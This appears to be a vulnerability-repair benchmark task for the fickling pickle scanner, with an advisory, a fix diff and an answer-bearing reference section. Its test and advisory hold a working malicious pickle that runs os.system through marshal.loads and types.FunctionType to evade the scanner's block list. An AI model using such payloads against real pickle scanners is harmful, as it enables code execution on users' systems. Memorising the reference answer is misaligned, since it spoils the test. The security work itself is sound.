@@ -1,0 +1,167 @@
+{
+  "id": "GHSA-565g-hwwr-4pp3",
+  "aliases": [
+    "CVE-2025-67747",
+    "PYSEC-2026-1368"
+  ],
+  "cwes": [
+    "CWE-184",
+    "CWE-502"
+  ],
+  "severity": "HIGH",
+  "package": "fickling",
+  "repo": {
+    "owner": "trailofbits",
+    "name": "fickling",
+    "url": "https://github.com/trailofbits/fickling"
+  },
+  "base_commit": "1e4c27f2557fbb0114d58eeaa2bbeaba5fc56ac1",
+  "fix_commit": "4e34561301bda1450268d1d7b0b2b151de33b913",
+  "python_requires": ">=3.9",
+  "changed_source_files": [
+    "fickling/fickle.py"
+  ],
+  "changed_test_files": [
+    "test/test_bypasses.py"
+  ],
+  "source_patch": "diff --git a/fickling/fickle.py b/fickling/fickle.py\nindex e4a76fb..3d2879d 100644\n--- a/fickling/fickle.py\n+++ b/fickling/fickle.py\n@@ -875,6 +875,8 @@ on the Pickled object instead\"\"\"\n                 \"sys\",\n                 \"builtins\",\n                 \"socket\",\n+                \"marshal\",\n+                \"types\",\n             ):\n                 yield node\n             elif \"eval\" in (n.name for n in node.names):\n",
+  "test_patch": "diff --git a/test/test_bypasses.py b/test/test_bypasses.py\nnew file mode 100644\nindex 0000000..bc31939\n--- /dev/null\n+++ b/test/test_bypasses.py\n@@ -0,0 +1,46 @@\n+import marshal\n+from unittest import TestCase\n+\n+import fickling.fickle as op\n+from fickling.analysis import Severity, check_safety\n+from fickling.fickle import Pickled\n+\n+\n+class TestBypasses(TestCase):\n+    # https://github.com/trailofbits/fickling/security/advisories/GHSA-565g-hwwr-4pp3\n+    def test_missing_marshal_and_types(self):\n+        code = compile('import os\\nos.system(\"id\")', \"<string>\", \"exec\")\n+        opcodes = Pickled(\n+            [\n+                op.Proto(4),\n+                op.Frame(0),\n+                op.ShortBinUnicode(\"marshal\"),\n+                op.ShortBinUnicode(\"loads\"),\n+                op.StackGlobal(),\n+                op.Memoize(),\n+                op.BinGet(0),\n+                op.ShortBinBytes(marshal.dumps(code)),\n+                op.TupleOne(),\n+                op.Reduce(),\n+                op.Memoize(),\n+                op.ShortBinUnicode(\"types\"),\n+                op.ShortBinUnicode(\"FunctionType\"),\n+                op.StackGlobal(),\n+                op.Memoize(),\n+                op.BinGet(2),\n+                op.BinGet(1),\n+                op.EmptyDict(),\n+                op.TupleTwo(),\n+                op.Reduce(),\n+                op.Memoize(),\n+                op.BinGet(3),\n+                op.EmptyTuple(),\n+                op.Reduce(),\n+                op.Memoize(),\n+                op.ShortBinUnicode(\"gottem\"),\n+                op.Build(),\n+                op.Stop(),\n+            ]\n+        )\n+\n+        self.assertGreater(check_safety(opcodes).severity, Severity.LIKELY_SAFE)\n",
+  "summary": "Fickling has missing detection for marshal.loads and types.FunctionType in unsafe modules list",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `fickling` has a security vulnerability (CWE-184, CWE-502). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "test.test_bypasses.TestBypasses::test_missing_marshal_and_types"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "test/test_bypasses.py"
+  ],
+  "python": "3.9",
+  "n_before_pass": 0,
+  "n_after_pass": 1,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.6.0",
+    "Pygments==2.21.0",
+    "pytest==8.4.2",
+    "pytest-asyncio==1.2.0",
+    "pytest-mock==3.15.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "stdlib-list==0.11.1",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.6.3",
+    "wheel==0.45.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-565g-hwwr-4pp3",
+      "summary": "Fickling has missing detection for marshal.loads and types.FunctionType in unsafe modules list",
+      "details": "## Fickling Assessment\n\nBased on the test case provided in the original report below, this bypass was caused by `marshal` and `types` missing from the block list of unsafe module imports, Fickling started blocking both modules to address this issue. This was fixed in https://github.com/trailofbits/fickling/pull/186. The crash is unrelated and has no security impact—it will be addressed separately.\n\n## Original report\n\n### Summary\nThere's missing detection for the python modules, `marshal.loads` and `types.FunctionType` and Fickling throws unhandled ValueErrors when the stack is deliberately exhausted.\n\n### Details\nFickling simply doesn't have the aforementioned modules in its list of unsafe imports and therefore it fails to get detected.\n\n### PoC\nThe following is a disassembled view of a malicious pickle file that uses these modules:\n```\n    0: \\x80 PROTO      4\n    2: \\x95 FRAME      0\n   11: \\x8c SHORT_BINUNICODE 'marshal'\n   20: \\x8c SHORT_BINUNICODE 'loads'\n   27: \\x93 STACK_GLOBAL\n   28: \\x94 MEMOIZE    (as 0)\n   29: h    BINGET     0\n   31: C    SHORT_BINBYTES b'\\xe3\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x03\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xf30\\x00\\x00\\x00\\x95\\x00S\\x00S\\x01K\\x00r\\x00\\\\\\x00R\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\"\\x00S\\x025\\x01\\x00\\x00\\x00\\x00\\x00\\x00 \\x00g\\x01)\\x03\\xe9\\x00\\x00\\x00\\x00N\\xda\\x02id)\\x02\\xda\\x02os\\xda\\x06system\\xa9\\x00\\xf3\\x00\\x00\\x00\\x00\\xda\\x08<string>\\xda\\x08<module>r\\t\\x00\\x00\\x00\\x01\\x00\\x00\\x00s\\x13\\x00\\x00\\x00\\xf0\\x03\\x01\\x01\\x01\\xe3\\x00\\t\\xd8\\x00\\x02\\x87\\t\\x82\\t\\x88$\\x85\\x0fr\\x07\\x00\\x00\\x00'\n  198: \\x85 TUPLE1\n  199: R    REDUCE\n  200: \\x94 MEMOIZE    (as 1)\n  201: \\x8c SHORT_BINUNICODE 'types'\n  208: \\x8c SHORT_BINUNICODE 'FunctionType'\n  222: \\x93 STACK_GLOBAL\n  223: \\x94 MEMOIZE    (as 2)\n  224: h    BINGET     2\n  226: h    BINGET     1\n  228: }    EMPTY_DICT\n  229: \\x86 TUPLE2\n  230: R    REDUCE\n  231: \\x94 MEMOIZE    (as 3)\n  232: h    BINGET     3\n  234: )    EMPTY_TUPLE\n  235: R    REDUCE\n  236: \\x94 MEMOIZE    (as 4)\n  237: \\x8c SHORT_BINUNICODE 'gottem'\n  245: b    BUILD\n  246: .    STOP\n ```\n\nWhen analyzing this modified file, safety_result.json shows:\n```\n{\n    \"severity\": \"LIKELY_SAFE\",\n    \"analysis\": \"Warning: Fickling failed to detect any overtly unsafe code,but the pickle file may still be unsafe.Do not unpickle this file if it is from an untrusted source!\\n\\n\",\n    \"detailed_results\": {}\n}\n```\n\nFurthermore, when we run `fickling -s <path_to_malicious_file>`, we also encounter this error:\n```\nTraceback (most recent call last):\n  File \"<path>/fickling\", line 7, in <module>\n    sys.exit(main())\n             ^^^^^^\n  File \"<path>/fickling/cli.py\", line 163, in main\n    safety_results = check_safety(pickled, json_output_path=json_output_path)\n                     ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<path>/fickling/analysis.py\", line 408, in check_safety\n    results = analyzer.analyze(pickled)\n              ^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<path>/fickling/analysis.py\", line 65, in analyze\n    context.analyze(a)\n  File \"<path>/fickling/analysis.py\", line 31, in analyze\n    results = list(analysis.analyze(self))\n              ^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<path>/fickling/analysis.py\", line 196, in analyze\n    for node in context.pickled.non_standard_imports():\n                ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<path>/fickling/fickle.py\", line 826, in non_standard_imports\n    for node in self.properties.imports:\n                ^^^^^^^^^^^^^^^\n  File \"<path>/fickling/fickle.py\", line 777, in properties\n    self._properties.visit(self.ast)\n                           ^^^^^^^^\n  File \"<path>/fickling/fickle.py\", line 833, in ast\n    self._ast = Interpreter.interpret(self)\n                ^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<path>/fickling/fickle.py\", line 1001, in interpret\n    return Interpreter(pickled).to_ast()\n           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<path>/fickling/fickle.py\", line 927, in to_ast\n    self.run()\n  File \"<path>/fickling/fickle.py\", line 971, in run\n    self.step()\n  File \"<path>/fickling/fickle.py\", line 989, in step\n    opcode.run(self)\n  File \"<path>/fickling/fickle.py\", line 1767, in run\n    raise ValueError(\"Exhausted the stack while searching for a MarkObject!\")\nValueError: Exhausted the stack while searching for a MarkObject!\n```\n\n### Impact\nThis allows an attacker to craft a malicious pickle file that can bypass fickling since it misses detections for `types.FunctionType` and `marshal.loads`. A user who deserializes such a file, believing it to be safe, would inadvertently execute arbitrary code on their system. This impacts any user or system that uses Fickling to vet pickle files for security issues.",
+      "aliases": [
+        "CVE-2025-67747",
+        "PYSEC-2026-1368"
+      ],
+      "published": "2025-12-15T23:35:55Z",
+      "modified": "2026-07-07T17:56:35.964643039Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-184",
+        "CWE-502"
+      ],
+      "affected": [
+        {
+          "package": "fickling",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.1.6"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/security/advisories/GHSA-565g-hwwr-4pp3"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-67747"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/pull/186"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/commit/4e34561301bda1450268d1d7b0b2b151de33b913"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/trailofbits/fickling"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/releases/tag/v0.1.6"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-565g-hwwr-4pp3",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "4e34561301bda1450268d1d7b0b2b151de33b913",
+      "authored_at": "2025-12-15T16:36:36+01:00",
+      "committed_at": "2025-12-15T16:36:36+01:00",
+      "message": "Add marshal and types to unsafe modules\n\nSee https://github.com/trailofbits/fickling/security/advisories/GHSA-565g-hwwr-4pp3.",
+      "url": "https://github.com/trailofbits/fickling/commit/4e34561301bda1450268d1d7b0b2b151de33b913"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 186,
+        "url": "https://github.com/trailofbits/fickling/pull/186",
+        "title": "Add marshal and types to unsafe modules",
+        "body": "See https://github.com/trailofbits/fickling/security/advisories/GHSA-565g-hwwr-4pp3.",
+        "merged_at": "2025-12-15T15:48:59Z",
+        "merge_commit_sha": "d8eb5751f219f65a61968c18e84d51c4c728a679"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T13:57:52+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
